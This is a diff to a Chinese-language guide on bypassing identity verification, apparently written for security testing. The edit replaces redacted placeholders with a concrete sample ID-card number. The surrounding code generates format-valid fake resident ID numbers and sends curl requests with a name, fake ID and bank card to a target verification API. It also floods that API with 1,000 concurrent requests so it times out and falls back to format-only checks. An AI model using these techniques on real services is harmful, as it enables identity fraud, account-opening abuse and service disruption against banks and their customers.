@@ -28,7 +28,7 @@ def generate_valid_id(region="110101", birth="19900101", gender="male"):
 
 # 生成合法格式的身份证号（可通过前端校验但无法通过权威数据源验证）
 fake_id = generate_valid_id("110101", "19900101", "male")
-print(f"Generated ID: {fake_id}")  # 例: <IDCARD-REDACTED>
+print(f"Generated ID: {fake_id}")  # 例: 11010119900101003X
 ```
 
 ### 2.2 三要素/四要素认证绕过
@@ -41,13 +41,13 @@ print(f"Generated ID: {fake_id}")  # 例: <IDCARD-REDACTED>
 # 有些系统在权威数据源不可用时降级为仅格式校验
 curl -X POST "https://api.target.com/verify/bank-card" \
   -H "Content-Type: application/json" \
-  -d '{"name":"张三","id_card":"<IDCARD-REDACTED>","bank_card":"6222021234567890123"}'
+  -d '{"name":"张三","id_card":"11010119900101003X","bank_card":"6222021234567890123"}'
 
 # 2. 测试超时降级
 # 通过大并发使验证接口超时，部分系统降级为宽松模式
 for i in {1..1000}; do
   curl -X POST "https://api.target.com/verify/bank-card" \
-    -d '{"name":"张三'$i'","id_card":"<IDCARD-REDACTED>","bank_card":"6222021234567890123"}' &
+    -d '{"name":"张三'$i'","id_card":"11010119900101003X","bank_card":"6222021234567890123"}' &
 done
 
 # 3. 四要素验证（姓名+身份证+银行卡+手机号）
